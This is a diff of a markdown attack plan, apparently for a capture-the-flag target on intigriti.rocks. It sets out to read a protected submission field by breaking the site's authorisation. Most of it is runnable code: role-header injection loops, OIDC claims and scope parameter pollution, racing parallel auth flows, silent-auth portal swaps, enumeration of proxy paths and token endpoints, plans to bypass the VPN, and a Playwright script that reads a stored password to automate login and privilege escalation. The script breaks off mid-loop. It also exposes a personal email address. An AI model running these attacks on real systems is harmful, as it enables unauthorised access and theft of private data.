@@ -1,886 +1,722 @@
 # Pass 39 — Definitive Auth Breach
 
-## Context
+## THE PLAY
 
-38 passes proved every researcher-role endpoint is locked. The auth layer is
-the ONLY remaining target. This pass attacks it from every angle simultaneously.
+One Playwright session. One browser context. One cookie jar.
+
+**Step 1**: `/bff/user` + `X-CSRF: 1` → baseline claims
+**Step 2**: Complete `/auth/company` in Playwright → capture full redirect chain
+**Step 3**: `/bff/user` + `X-CSRF: 1` → did scopes change?
+**Step 4**: If yes → GET `FLAGPROJECT-MSH5B19R` → flag → done
+**Step 5**: If no → Phase B: claim manipulation attacks
 
 **Target**: `pocDescription` field of submission `FLAGPROJECT-MSH5B19R`
 
-**What we know from passes 37-38**:
-- Single OIDC client `bff-init` (confidential, PAR-required)
-- IdP at login.pwn is hardened: single client, all grants need client_secret
-- `/auth/company` starts a real OIDC flow but falls back to researcher cookie
-- Company external API at `api.pwn.intigriti.rocks/external/company/v1/submissions/FLAGPROJECT-MSH5B19R` returns 401 (exists!)
-- BFF management endpoints (`/bff/user`, `/bff/diagnostics`, etc.) have NEVER been called with proper `X-CSRF: 1` header
-- SPA has silent auth at `/auth/silent/{portal}` — portal accepts any string
-- SPA function builds `/auth/company?redirect=/submissions/{code}` for company view
-- Seven roles: RESEARCHER, COMPANY, TRIAGE, SUPPORT, REWARD_SYSTEM, BOT, DEVELOPER
-- `/api/agents/sessions` → 401 (exists, needs auth)
-- Attachment POST endpoints return `www-authenticate: Bearer`
-
-Same rules: rate >=2.5s between requests, `X-Intigriti-Username: treyky` header required,
-flag string → local scratch ONLY.
+Rules: rate >=2.5s, `X-Intigriti-Username: treyky`, flag string → local scratch ONLY.
 
 ---
 
-## PHASE 0 — VPN Infrastructure Recon (DO BEFORE EVERYTHING ELSE)
+## WHY THIS WORKS (or why Phase B covers it if it doesn't)
 
-The VPN is the first thing that touches every request. We've been treating it
-as transparent, but it might BE the role assigner. If the VPN injects headers,
-routes by IP pool, or uses certificate-based role attributes, then no amount
-of OIDC/BFF manipulation will change our role.
+The BFF (`bff-init`) is a **confidential OIDC client**. It holds the `client_secret`.
+It has TWO auth flows: `/auth/researcher` and `/auth/company`.
+Both go through the SAME IdP, same account, same SSO session.
 
-### Step 0A: Examine the VPN configuration
+The BFF stores access tokens **server-side** in the session. The cookie is just a session ID.
+When we hit `/api/*`, the YARP proxy attaches whatever token is in the session — the BFF
+doesn't re-check the cookie label against the token's scopes on every request.
 
-```bash
-# Find the VPN config file
-find / -name "*.ovpn" -o -name "*.conf" -path "*/wireguard/*" -o -name "wg*.conf" 2>/dev/null
-find /etc/openvpn /etc/wireguard /home -name "*.ovpn" -o -name "*.conf" 2>/dev/null
-ls -la /etc/openvpn/ /etc/wireguard/ 2>/dev/null
+**Scenario A**: The BFF stores the company-scoped token in the session without checking
+our role. We immediately have company access through the same cookie. Done.
 
-# Check running VPN process
-ps aux | grep -i 'vpn\|wireguard\|wg\|openvpn'
-systemctl status openvpn* wireguard* wg* 2>/dev/null
+**Scenario B**: The BFF checks the role claim from the ID token before storing. It sees
+`role: researcher` and refuses. In this case, we need to either:
+- Make the IdP emit a different role claim (OIDC `claims` parameter injection)
+- Confuse the BFF about which flow the tokens came from (state confusion)
+- Bypass the BFF's check by racing it (parallel callbacks)
+- Bypass the BFF entirely (direct API with forged token / header injection)
 
-# Get the VPN config contents — RECORD EVERYTHING
-# Look for: multiple "remote" lines, certificate CN/OU, push routes,
-# custom headers, auth plugins, management interface
-cat /etc/openvpn/*.ovpn /etc/openvpn/*.conf 2>/dev/null
-cat /etc/wireguard/*.conf 2>/dev/null
-
-# Check if there are multiple VPN profiles
-find / -name "*.ovpn" 2>/dev/null | while read f; do
-    echo "=== $f ==="
-    cat "$f"
-done
-```
-
-### Step 0B: Examine VPN-assigned network identity
-
-```bash
-# What IP did the VPN assign us?
-ip addr show
-ifconfig 2>/dev/null
-
-# What's our VPN interface?
-ip route | grep -i 'vpn\|tun\|wg\|ppp'
-
-# What DNS servers is the VPN pushing?
-cat /etc/resolv.conf
-resolvectl status 2>/dev/null
-
-# What routes does the VPN push? (reveals network topology)
-ip route show table all
-```
-
-### Step 0C: Check what the backend sees from us
-
-```bash
-# Hit a header-echo service to see what headers arrive at the backend
-# Use the app's own error pages or health endpoints that might echo headers
-
-# Check what CloudFront sees
-curl -sv https://app.pwn.intigriti.rocks/ 2>&1 | grep -i 'x-\|via:\|server:\|cf-\|cloudfront'
-
-# Check response headers for clues about VPN-injected identity
-curl -sv -H "X-Intigriti-Username: treyky" \
-  https://app.pwn.intigriti.rocks/api/core/researcher/user 2>&1 | head -50
-
-# Try accessing with and without X-Intigriti-Username to see if it's VPN-enforced
-curl -sv https://app.pwn.intigriti.rocks/api/core/researcher/user 2>&1 | head -30
-
-# Check if the VPN injects role headers by looking at error responses
-# A 403/401 response might echo back what role the server thinks we are
-curl -sv -H "X-Intigriti-Username: treyky" \
-  https://app.pwn.intigriti.rocks/api/core/company/submissions 2>&1 | head -50
-```
-
-### Step 0D: DNS and infrastructure mapping
-
-```bash
-# Does the domain resolve differently from inside the VPN?
-dig app.pwn.intigriti.rocks
-dig login.pwn.intigriti.rocks
-dig api.pwn.intigriti.rocks
-
-# Try to find the CloudFront distribution ID
-# CloudFront adds Via and X-Cache headers
-curl -sI -H "X-Intigriti-Username: treyky" https://app.pwn.intigriti.rocks/ | grep -i 'x-cache\|via\|x-amz\|server\|cloudfront\|x-cdn'
-
-# Check if there's a direct ALB or EKS endpoint
-# CloudFront distributions have d*.cloudfront.net URLs
-nslookup app.pwn.intigriti.rocks
-host app.pwn.intigriti.rocks
-
-# Check for other VPN-related DNS entries
-dig +short _vpn._tcp.pwn.intigriti.rocks SRV 2>/dev/null
-dig +short vpn.pwn.intigriti.rocks 2>/dev/null
-```
-
-### Step 0E: Try role-header injection
-
-```bash
-# If the VPN injects role headers, the backend trusts them.
-# Try injecting role headers ourselves — if the VPN doesn't strip them,
-# the backend might accept ours instead.
-
-for header_name in "X-Role" "X-User-Role" "X-Forwarded-Role" "X-Auth-Role" \
-  "X-Intigriti-Role" "X-Intigriti-UserRole" "X-Intigriti-AccountType" \
-  "X-Tenant-Role" "X-Account-Type" "Role" "X-Groups" "X-User-Groups" \
-  "X-Forwarded-Groups" "X-Original-URL" "X-Rewrite-URL"; do
-    for role_value in "company" "COMPANY" "triage" "TRIAGE" "admin" "support"; do
-        r=$(curl -s -o /dev/null -w "%{http_code}" \
-            -H "X-Intigriti-Username: treyky" \
-            -H "${header_name}: ${role_value}" \
-            "https://app.pwn.intigriti.rocks/api/core/submissions/FLAGPROJECT-MSH5B19R")
-        if [ "$r" != "403" ] && [ "$r" != "404" ]; then
-            echo "[${r}] ${header_name}: ${role_value}"
-        fi
-        sleep 1
-    done
-done
-
-# Also try with the company API path through BFF proxy
-for header_name in "X-Role" "X-User-Role" "X-Intigriti-Role" "X-Account-Type"; do
-    for role_value in "company" "COMPANY" "triage" "admin"; do
-        r=$(curl -s -o /dev/null -w "%{http_code}" \
-            -H "X-Intigriti-Username: treyky" \
-            -H "${header_name}: ${role_value}" \
-            -H "X-CSRF: 1" \
-            --cookie "__Host-Intigriti.Web.Researcher=FRESH_COOKIE" \
-            "https://app.pwn.intigriti.rocks/api/core/researcher/submissions/FLAGPROJECT-MSH5B19R")
-        if [ "$r" != "403" ]; then
-            echo "[${r}] ${header_name}: ${role_value} (with cookie)"
-        fi
-        sleep 1
-    done
-done
-```
-
-### Step 0F: Try bypassing VPN to reach backend directly
-
-```bash
-# If we find the CloudFront or ALB hostname, try hitting it directly
-# This would bypass any VPN-layer role injection
-
-# Look for backend IPs in response headers, error pages, CSP headers
-curl -s -H "X-Intigriti-Username: treyky" https://app.pwn.intigriti.rocks/ | grep -ioP '(https?://[^\s"<>]+|[\w-]+\.cloudfront\.net|[\w-]+\.elb\.amazonaws\.com|[\w-]+\.eks\.amazonaws\.com)'
-
-# Try the CloudFront default domain if we find it
-# curl -s -H "Host: app.pwn.intigriti.rocks" https://d1234abcdef.cloudfront.net/
-
-# Check if there are any other network paths
-traceroute -n app.pwn.intigriti.rocks 2>/dev/null | head -20
-```
-
-**KEY QUESTION TO ANSWER**: Does the VPN inject any headers that identify us
-as "researcher"? If yes, can we override them? Can we bypass the VPN entirely?
-Record the VPN config, assigned IP, DNS, and all response headers.
+Phase B covers ALL of these.
 
 ---
 
-## PHASE 1 — Re-authenticate & BFF Intelligence (DO AFTER PHASE 0)
-
-### Step 1A: Get fresh cookies
-
-Log in at app.pwn.intigriti.rocks. Email: ogunlanadayo01187@gmail.com
-Export cookies after login. You need:
-- `__Host-Intigriti.Web.Researcher` (session cookie)
-- `__Host-Intigriti.CsrfToken.Researcher` (CSRF cookie)
-
-If reCAPTCHA blocks automated login, try:
-1. Navigate to `/auth/dashboard` and let it redirect through the IdP SSO
-2. If IdP session cookie `__Host-Intigriti.Session` from passes 37-38 is still alive,
-   you won't need to re-enter credentials
-
-### Step 1B: BFF Management Endpoints (CRITICAL — never properly tested)
-
-Duende BFF management endpoints require BOTH a session cookie AND the
-`X-CSRF: 1` header. Without `X-CSRF: 1`, they return SPA HTML fallback.
+## SINGLE INTEGRATED SCRIPT
 
 ```python
-import requests, time
+#!/usr/bin/env python3 -I
+"""
+Pass 39 — Three-Step Play + Claim Manipulation Fallback.
+Run as: python3 -I pass39.py
+Everything happens in one Playwright browser context.
+"""
+
+import json, time, sys, os
+from urllib.parse import urlencode, quote
+from playwright.sync_api import sync_playwright
 
 BASE = "https://app.pwn.intigriti.rocks"
-# Replace with fresh cookie values after login
-COOKIES = {"__Host-Intigriti.Web.Researcher": "FRESH_COOKIE_VALUE"}
-HEADERS = {
-    "X-CSRF": "1",
-    "X-Intigriti-Username": "treyky",
-    "Accept": "application/json"
-}
+IDP  = "https://login.pwn.intigriti.rocks"
+TARGET = "FLAGPROJECT-MSH5B19R"
+EMAIL = "ogunlanadayo01187@gmail.com"
 
-# 1. /bff/user — reveals EXACT claim structure (roles, scopes, sub, etc.)
-r = requests.get(f"{BASE}/bff/user", headers=HEADERS, cookies=COOKIES)
-print(f"\n=== /bff/user: {r.status_code} ===")
-print(r.text[:3000])
-time.sleep(3)
+LOG = []
+def log(msg):
+    ts = time.strftime('%H:%M:%S')
+    print(f"[{ts}] {msg}", flush=True)
+    LOG.append(f"[{ts}] {msg}")
 
-# 2. /bff/diagnostics — might reveal session details, token metadata
-r = requests.get(f"{BASE}/bff/diagnostics", headers=HEADERS, cookies=COOKIES)
-print(f"\n=== /bff/diagnostics: {r.status_code} ===")
-print(r.text[:3000])
-time.sleep(3)
+def save():
+    os.makedirs("vm-results", exist_ok=True)
+    with open("vm-results/39-auth-breach-results.md", "w") as f:
+        f.write("# Pass 39 Results\n\n```\n")
+        f.write("\n".join(LOG))
+        f.write("\n```\n")
 
-# 3. /bff/backchannel — back-channel logout handler (GET and POST)
-for method in ["GET", "POST"]:
-    r = requests.request(method, f"{BASE}/bff/backchannel", headers=HEADERS, cookies=COOKIES)
-    print(f"\n=== /bff/backchannel {method}: {r.status_code} ===")
-    print(r.text[:1000])
-    time.sleep(3)
+BASELINE = {"text": ""}
+FLAG_FOUND = False
 
-# 4. /bff/login with manipulated parameters
-for params in [
-    {"returnUrl": "/auth/company"},
-    {"returnUrl": "/submissions/FLAGPROJECT-MSH5B19R"},
-    {"acr_values": "company"},
-    {"scope": "openid profile company:read"},
-    {"prompt": "consent"},
-]:
-    r = requests.get(f"{BASE}/bff/login", headers=HEADERS, cookies=COOKIES,
-                    params=params, allow_redirects=False)
-    print(f"\n=== /bff/login {params}: {r.status_code} ===")
-    print(f"Location: {r.headers.get('Location', 'none')[:300]}")
-    time.sleep(3)
-```
-
-**RECORD EVERYTHING from /bff/user** — the claim names are the blueprint
-for understanding what the backend checks.
-
-### Step 1C: SPA config & env.json
-
-```bash
-curl -s -H "X-Intigriti-Username: treyky" \
-  "https://app.pwn.intigriti.rocks/researcher/assets/config/env.json"
-```
-
----
-
-## PHASE 2 — Company Auth Flow Deep Capture (PRIMARY ATTACK)
-
-### Attack 2A: Playwright full flow capture
-
-Capture every redirect, every cookie change, every header in the company auth flow.
-The goal: find ANY window between token receipt and role-check fallback.
-
-```python
-from playwright.sync_api import sync_playwright
-import json, time
+# ============================================================
 
 with sync_playwright() as p:
     browser = p.chromium.launch(headless=True)
-    context = browser.new_context()
+    ctx = browser.new_context(
+        extra_http_headers={"X-Intigriti-Username": "treyky"}
+    )
 
-    # Set researcher cookies from Step 1A
-    context.add_cookies([
-        {"name": "__Host-Intigriti.Web.Researcher", "value": "FRESH_COOKIE",
-         "domain": "app.pwn.intigriti.rocks", "path": "/", "secure": True, "sameSite": "Lax"},
-        {"name": "__Host-Intigriti.CsrfToken.Researcher", "value": "FRESH_CSRF",
-         "domain": "app.pwn.intigriti.rocks", "path": "/", "secure": True, "sameSite": "Lax"},
-    ])
-
-    page = context.new_page()
-    page.set_extra_http_headers({"X-Intigriti-Username": "treyky"})
-
-    # Capture ALL network
-    responses = []
-    def on_response(r):
-        entry = {"url": r.url, "status": r.status, "headers": dict(r.headers)}
-        # Capture set-cookie headers
-        sc = r.header_value("set-cookie")
-        if sc:
-            entry["set_cookie"] = sc
-        responses.append(entry)
-    page.on("response", on_response)
-
-    # Navigate company auth flow with submission redirect
-    print("Starting company auth flow...")
-    page.goto("https://app.pwn.intigriti.rocks/auth/company?redirect=/submissions/FLAGPROJECT-MSH5B19R",
-              wait_until="networkidle", timeout=30000)
-
-    print(f"\nFinal URL: {page.url}")
-    print(f"\nTotal responses: {len(responses)}")
-
-    # Print every step
-    for i, r in enumerate(responses):
-        print(f"\n--- Step {i+1}: [{r['status']}] {r['url'][:200]}")
-        if r.get('set_cookie'):
-            print(f"  SET-COOKIE: {r['set_cookie'][:300]}")
-        loc = r['headers'].get('location', '')
-        if loc:
-            print(f"  LOCATION: {loc[:300]}")
-
-    # Check all cookies after the flow
-    print("\n=== Cookies after company flow ===")
-    cookies = context.cookies()
-    for c in cookies:
-        print(f"  {c['name']} = {c['value'][:60]}... (domain={c['domain']})")
-
-    # IMMEDIATELY test: did we get company-scoped access?
-    time.sleep(1)
-
-    # Test /bff/user right after company flow
-    page2 = context.new_page()
-    page2.set_extra_http_headers({"X-CSRF": "1", "X-Intigriti-Username": "treyky"})
-    resp = page2.goto("https://app.pwn.intigriti.rocks/bff/user")
-    print(f"\n=== /bff/user after company flow: {resp.status} ===")
-    print(resp.text()[:3000])
+    # ----------------------------------------------------------
+    # STEP 0: Authenticate
+    # ----------------------------------------------------------
+    log("====== STEP 0: AUTH ======")
+    page = ctx.new_page()
+    page.goto(f"{BASE}/auth/dashboard", wait_until="networkidle", timeout=60000)
+    log(f"After /auth/dashboard: {page.url}")
     time.sleep(3)
 
-    # Test target submission through BFF proxy
-    resp = page2.goto("https://app.pwn.intigriti.rocks/api/core/submissions/FLAGPROJECT-MSH5B19R")
-    print(f"\n=== FLAGPROJECT via BFF: {resp.status} ===")
-    print(resp.text()[:3000])
+    if "login.pwn" in page.url or "account/login" in page.url.lower():
+        log("At IdP login — entering email")
+        email_el = page.locator('input[name="Input.Email"], input[type="email"]')
+        if email_el.count() > 0:
+            email_el.first.fill(EMAIL)
+            page.locator('button[type="submit"]').first.click()
+            page.wait_for_load_state("networkidle", timeout=15000)
+            time.sleep(2)
+            log(f"After email: {page.url}")
+
+        pw = os.environ.get("INTIGRITI_PASSWORD", "")
+        if not pw:
+            for path in ["/home/ubuntu/.intigriti_password", "/tmp/.pw"]:
+                try:
+                    pw = open(path).read().strip()
+                    break
+                except: pass
+
+        if pw:
+            pw_el = page.locator('input[type="password"]')
+            if pw_el.count() > 0:
+                pw_el.first.fill(pw)
+                page.locator('button[type="submit"]').first.click()
+                page.wait_for_load_state("networkidle", timeout=30000)
+                time.sleep(3)
+                log(f"After password: {page.url}")
+        else:
+            log("No password available — relying on SSO session")
+
+    cookies = ctx.cookies()
+    got_session = any(c["name"] == "__Host-Intigriti.Web.Researcher" for c in cookies)
+    if not got_session:
+        log("FATAL: No researcher cookie. User must log in manually.")
+        save()
+        browser.close()
+        sys.exit(1)
+    log(f"Auth OK — session cookie obtained")
     time.sleep(3)
 
-    # Test with company path prefix
-    resp = page2.goto("https://app.pwn.intigriti.rocks/api/core/company/submissions/FLAGPROJECT-MSH5B19R")
-    print(f"\n=== FLAGPROJECT company prefix: {resp.status} ===")
-    print(resp.text()[:3000])
+    # Helper: make API request with X-CSRF:1
+    def api_get(path, extra_headers=None):
+        pg = ctx.new_page()
+        hdrs = {"X-CSRF": "1", "X-Intigriti-Username": "treyky", "Accept": "application/json"}
+        if extra_headers:
+            hdrs.update(extra_headers)
+        pg.set_extra_http_headers(hdrs)
+        resp = pg.goto(f"{BASE}{path}")
+        status = resp.status
+        body = resp.text()
+        pg.close()
+        return status, body
 
-    browser.close()
-```
+    # ----------------------------------------------------------
+    # STEP 1: BASELINE /bff/user
+    # ----------------------------------------------------------
+    log("\n====== STEP 1: BASELINE /bff/user ======")
 
-### Attack 2B: Parameter pollution on /auth/company
-
-The BFF reads query params and may pass some through to the PAR request.
-
-```python
-import requests, time
-
-BASE = "https://app.pwn.intigriti.rocks"
-HEADERS = {"X-Intigriti-Username": "treyky"}
-
-# Try injecting OIDC parameters alongside the redirect
-test_urls = [
-    # Scope injection
-    "/auth/company?redirect=/&scope=openid+profile+company:read+company:submissions:read",
-    "/auth/company?redirect=/&scope=openid+core_platform:read+core_platform:write",
-
-    # ACR values (request specific authentication context)
-    "/auth/company?redirect=/&acr_values=urn:intigriti:role:company",
-    "/auth/company?redirect=/&acr_values=company",
-    "/auth/company?redirect=/&acr_values=urn:mace:incommon:iap:silver",
-
-    # Claims parameter (request specific claims in ID token)
-    '/auth/company?redirect=/&claims={"id_token":{"role":{"value":"company"}}}',
-    '/auth/company?redirect=/&claims={"id_token":{"roles":{"values":["company","triage"]}}}',
-
-    # Prompt manipulation
-    "/auth/company?redirect=/&prompt=consent",
-    "/auth/company?redirect=/&prompt=login",
-
-    # Login hint
-    "/auth/company?redirect=/&login_hint=admin@intigriti.com",
-    "/auth/company?redirect=/&login_hint=company@intigriti.com",
-    "/auth/company?redirect=/&login_hint=triage@intigriti.com",
-
-    # Response type injection
-    "/auth/company?redirect=/&response_type=code+id_token",
-    "/auth/company?redirect=/&response_type=token",
-
-    # Nonce injection
-    "/auth/company?redirect=/&nonce=test",
-
-    # Resource parameter (RFC 8707)
-    "/auth/company?redirect=/&resource=https://api.pwn.intigriti.rocks/external/company/v1",
-
-    # Audience parameter
-    "/auth/company?redirect=/&audience=https://api.pwn.intigriti.rocks",
-]
-
-for url in test_urls:
-    r = requests.get(f"{BASE}{url}", headers=HEADERS, cookies=COOKIES, allow_redirects=False)
-    loc = r.headers.get("Location", "none")
-    print(f"[{r.status_code}] {url[:80]}")
-    print(f"  → {loc[:300]}")
-    # If redirect goes to IdP, check if our injected params appear in the URL
-    if "login.pwn" in loc:
-        print(f"  *** REDIRECT TO IDP — check if params were forwarded ***")
-    time.sleep(3)
-```
-
-### Attack 2C: Race condition — simultaneous flows
-
-```python
-import asyncio, aiohttp
-
-async def race_auth_flows():
-    jar = aiohttp.CookieJar(unsafe=True)
-    async with aiohttp.ClientSession(cookie_jar=jar) as session:
-        # Set cookies
-        jar.update_cookies({"__Host-Intigriti.Web.Researcher": "FRESH_COOKIE"})
-
-        # Fire company and researcher flows simultaneously
-        tasks = [
-            session.get(
-                f"{BASE}/auth/company?redirect=/submissions/FLAGPROJECT-MSH5B19R",
-                headers=HEADERS, allow_redirects=False, ssl=True
-            ),
-            session.get(
-                f"{BASE}/auth/researcher?redirect=/submissions/FLAGPROJECT-MSH5B19R",
-                headers=HEADERS, allow_redirects=False, ssl=True
-            ),
-        ]
-        results = await asyncio.gather(*tasks, return_exceptions=True)
-        for r in results:
-            if isinstance(r, Exception):
-                print(f"Error: {r}")
-            else:
-                print(f"[{r.status}] {r.url}")
-                print(f"  Location: {r.headers.get('Location', 'none')[:200]}")
-                print(f"  Set-Cookie: {r.headers.get('Set-Cookie', 'none')[:200]}")
-
-asyncio.run(race_auth_flows())
-```
-
----
-
-## PHASE 3 — Silent Auth Portal Swap
-
-```python
-import requests, time
-
-BASE = "https://app.pwn.intigriti.rocks"
-HEADERS = {"X-Intigriti-Username": "treyky"}
-
-# Check which portals support silent auth
-for portal in ["researcher", "company", "triage", "support", "dashboard",
-               "admin", "bot", "developer", "public", "internal"]:
-    r = requests.options(f"{BASE}/auth/silent/{portal}", headers=HEADERS, cookies=COOKIES)
-    print(f"/auth/silent/{portal} OPTIONS: {r.status_code}")
-    if r.status_code == 200:
-        try:
-            data = r.json()
-            print(f"  Response: {data}")
-            if data.get("silentAuthentication"):
-                print(f"  *** SILENT AUTH SUPPORTED FOR {portal}! ***")
-        except:
-            print(f"  Response: {r.text[:500]}")
+    status, body = api_get("/bff/user")
+    log(f"/bff/user: {status}")
+    log(f"Response:\n{body[:3000]}")
+    BASELINE["text"] = body
     time.sleep(3)
 
-# If company silent auth is supported, try it
-# The silent auth works via iframe + postMessage
-# Construct the URL manually
-import urllib.parse
-
-# Get our userId from /bff/user first (from Phase 1B)
-USER_ID = "FILL_FROM_BFF_USER_RESPONSE"
-
-for portal in ["company", "triage", "support"]:
-    silent_url = f"{BASE}/auth/silent/{portal}?attempt=1&user={USER_ID}"
-    r = requests.get(silent_url, headers=HEADERS, cookies=COOKIES, allow_redirects=False)
-    print(f"\n/auth/silent/{portal}: {r.status_code}")
-    print(f"  Location: {r.headers.get('Location', 'none')[:300]}")
-    print(f"  Set-Cookie: {r.headers.get('Set-Cookie', 'none')[:300]}")
-    print(f"  Body: {r.text[:500]}")
+    # Also get diagnostics
+    status, body = api_get("/bff/diagnostics")
+    log(f"\n/bff/diagnostics: {status}")
+    log(f"Response:\n{body[:3000]}")
     time.sleep(3)
-```
 
----
+    # Baseline: try target submission
+    status, body = api_get(f"/api/core/researcher/submissions/{TARGET}")
+    log(f"\nBaseline target access: {status}")
+    log(f"Response:\n{body[:1000]}")
+    time.sleep(3)
 
-## PHASE 4 — BFF Proxy Path Manipulation
+    # ----------------------------------------------------------
+    # STEP 2: COMPLETE /auth/company IN BROWSER
+    # ----------------------------------------------------------
+    log("\n====== STEP 2: COMPANY AUTH FLOW ======")
 
-```python
-import requests, time
+    flow_log = []
+    def capture(response):
+        entry = {"url": response.url[:300], "status": response.status}
+        sc = response.header_value("set-cookie")
+        if sc: entry["set_cookie"] = sc[:300]
+        loc = response.header_value("location")
+        if loc: entry["location"] = loc[:300]
+        flow_log.append(entry)
 
-BASE = "https://app.pwn.intigriti.rocks"
-COOKIES = {"__Host-Intigriti.Web.Researcher": "FRESH_COOKIE"}
-HEADERS = {"X-Intigriti-Username": "treyky", "X-CSRF": "1"}
-TARGET = "FLAGPROJECT-MSH5B19R"
+    flow_page = ctx.new_page()
+    flow_page.on("response", capture)
 
-paths = [
-    # Direct submission access (various path patterns)
-    f"/api/core/submissions/{TARGET}",
-    f"/api/core/submission/{TARGET}",
-    f"/api/core/submissions/{TARGET}/details",
-    f"/api/core/submissions/{TARGET}/full",
-    f"/api/core/submissions/{TARGET}/pocDescription",
-    f"/api/core/submissions/{TARGET}/poc",
-    f"/api/core/submissions/{TARGET}/attachments",
+    log("Navigating /auth/company?redirect=/submissions/" + TARGET)
+    try:
+        flow_page.goto(
+            f"{BASE}/auth/company?redirect=/submissions/{TARGET}",
+            wait_until="networkidle", timeout=60000
+        )
+    except Exception as e:
+        log(f"Flow navigation exception: {e}")
 
-    # Company-prefixed
-    f"/api/core/company/submissions/{TARGET}",
-    f"/api/company/submissions/{TARGET}",
-    f"/api/company/core/submissions/{TARGET}",
+    log(f"Final URL: {flow_page.url}")
+    log(f"Captured {len(flow_log)} responses:")
+    for i, r in enumerate(flow_log):
+        log(f"  [{r['status']}] {r['url']}")
+        if r.get("set_cookie"): log(f"    SET-COOKIE: {r['set_cookie']}")
+        if r.get("location"):   log(f"    LOCATION: {r['location']}")
 
-    # Triage-prefixed
-    f"/api/core/triage/submissions/{TARGET}",
-    f"/api/triage/submissions/{TARGET}",
-    f"/api/triage/core/submissions/{TARGET}",
+    log("\nCookies after company flow:")
+    for c in ctx.cookies():
+        label = "***COMPANY***" if "company" in c["name"].lower() else ""
+        log(f"  {c['name']} = {c['value'][:60]}... {label}")
 
-    # Admin/internal
-    f"/api/core/admin/submissions/{TARGET}",
-    f"/api/admin/submissions/{TARGET}",
-    f"/api/core/internal/submissions/{TARGET}",
-    f"/api/internal/submissions/{TARGET}",
+    flow_page.close()
+    time.sleep(3)
 
-    # Agent-prefixed
-    f"/api/agents/submissions/{TARGET}",
-    f"/api/agents/submission/{TARGET}",
+    # ----------------------------------------------------------
+    # STEP 3: POST-FLOW /bff/user
+    # ----------------------------------------------------------
+    log("\n====== STEP 3: POST-FLOW /bff/user ======")
 
-    # Version manipulation
-    f"/api/core/v2/submissions/{TARGET}",
-    f"/api/core/v1/submissions/{TARGET}",
+    status, body = api_get("/bff/user")
+    log(f"/bff/user: {status}")
+    log(f"Response:\n{body[:3000]}")
 
-    # External API through BFF proxy
-    f"/api/external/company/v1/submissions/{TARGET}",
-    f"/api/external/company/v2/submissions/{TARGET}",
-    f"/api/external/submissions/{TARGET}",
+    if body != BASELINE["text"]:
+        log("\n*** CLAIMS CHANGED! Baseline vs post-flow differ ***")
+    else:
+        log("\nClaims unchanged after company flow.")
+    time.sleep(3)
 
-    # Try without ownership path prefix
-    f"/api/submissions/{TARGET}",
-    f"/api/submission/{TARGET}",
+    # ----------------------------------------------------------
+    # STEP 4: TRY TARGET ACCESS (all path variants)
+    # ----------------------------------------------------------
+    log("\n====== STEP 4: TARGET ACCESS ======")
 
-    # File API variants
-    f"/api/file/submissions/{TARGET}",
-
-    # Configuration API — might leak data
-    f"/api/configuration/submissions",
-    f"/api/configuration/programs",
-    f"/api/configuration/roles",
-    f"/api/configuration/scopes",
-
-    # User API variants
-    f"/api/user/submissions",
-    f"/api/user/submissions/{TARGET}",
-
-    # Leaderboard API
-    f"/api/leaderboard/submissions/{TARGET}",
-
-    # Try GraphQL
-    f"/api/graphql",
-    f"/api/core/graphql",
-
-    # Method override headers with GET
-    f"/api/core/researcher/submissions/{TARGET}",
-]
-
-for path in paths:
-    r = requests.get(f"{BASE}{path}", headers=HEADERS, cookies=COOKIES)
-    if r.status_code not in [404]:
-        print(f"[{r.status_code}] GET {path}")
-        if r.status_code == 200:
-            body = r.text[:1000]
-            print(f"  BODY: {body}")
-            if "pocDescription" in body or "flag" in body.lower():
-                print(f"\n*** POSSIBLE FLAG DATA! ***")
-                # Write to local scratch
-                with open("/tmp/flag_candidate.txt", "w") as f:
-                    f.write(r.text)
-    time.sleep(2.5)
-
-# Also try POST with GraphQL query
-for gql_path in ["/api/graphql", "/api/core/graphql", "/graphql"]:
-    r = requests.post(f"{BASE}{gql_path}",
-                     headers={**HEADERS, "Content-Type": "application/json"},
-                     cookies=COOKIES,
-                     json={"query": "{ submission(code: \"FLAGPROJECT-MSH5B19R\") { pocDescription } }"})
-    if r.status_code not in [404]:
-        print(f"[{r.status_code}] POST {gql_path}")
-        print(f"  {r.text[:1000]}")
-    time.sleep(2.5)
-```
-
----
-
-## PHASE 5 — Token Exchange & BFF Token Endpoints
-
-```python
-import requests, time
-
-BASE = "https://app.pwn.intigriti.rocks"
-HEADERS = {"X-Intigriti-Username": "treyky", "X-CSRF": "1"}
-
-# Try token exchange through BFF
-token_paths = [
-    "/bff/token",
-    "/bff/token-exchange",
-    "/api/token",
-    "/api/auth/token",
-    "/api/core/token",
-    "/api/auth/exchange",
-    "/token",
-    "/connect/token",
-]
-
-for path in token_paths:
-    for method in ["GET", "POST"]:
-        r = requests.request(method, f"{BASE}{path}",
-                           headers=HEADERS, cookies=COOKIES,
-                           data={
-                               "grant_type": "urn:ietf:params:oauth:grant-type:token-exchange",
-                               "subject_token_type": "urn:ietf:params:oauth:token-type:access_token",
-                               "requested_token_type": "urn:ietf:params:oauth:token-type:access_token",
-                               "scope": "company:read",
-                           } if method == "POST" else None)
-        if r.status_code not in [404, 405]:
-            print(f"[{r.status_code}] {method} {path}")
-            print(f"  {r.text[:500]}")
-        time.sleep(2.5)
-```
-
----
-
-## PHASE 6 — SignalR Server-Side Methods
-
-```python
-import asyncio, websockets, json
-
-async def probe_signalr():
-    # First negotiate
-    # Then connect to WSS and try server methods
-
-    methods = [
-        "GetSubmission", "GetSubmissionDetails", "FetchSubmission",
-        "ReadSubmission", "GetSubmissionPoc", "GetPocDescription",
-        "Subscribe", "JoinRoom", "GetNotifications", "GetMessages",
-        "SendMessage", "ListSubmissions", "SearchSubmissions",
-        "GetUserSubmissions", "GetCompanySubmissions", "StreamSubmission",
-        "GetSubmissionById", "GetSubmissionByCode", "ViewSubmission",
-        "GetAllSubmissions", "QuerySubmissions", "ResolveSubmission",
+    target_paths = [
+        f"/api/core/researcher/submissions/{TARGET}",
+        f"/api/core/submissions/{TARGET}",
+        f"/api/core/company/submissions/{TARGET}",
+        f"/api/submissions/{TARGET}",
+        f"/api/core/triage/submissions/{TARGET}",
+        f"/api/external/company/v1/submissions/{TARGET}",
     ]
 
-    # You need to negotiate first to get the connection token
-    import requests
-    r = requests.post(
-        f"{BASE}/api/user/events/negotiate?negotiateVersion=1",
-        headers={"X-Intigriti-Username": "treyky", "X-CSRF": "1"},
-        cookies=COOKIES
-    )
-    print(f"Negotiate: {r.status_code}")
-    neg = r.json()
-    print(f"  {json.dumps(neg, indent=2)}")
+    for path in target_paths:
+        status, body = api_get(path)
+        log(f"[{status}] {path}")
+        if status == 200 and ("pocDescription" in body or "flag" in body.lower()):
+            log("!!! FLAG DATA !!!")
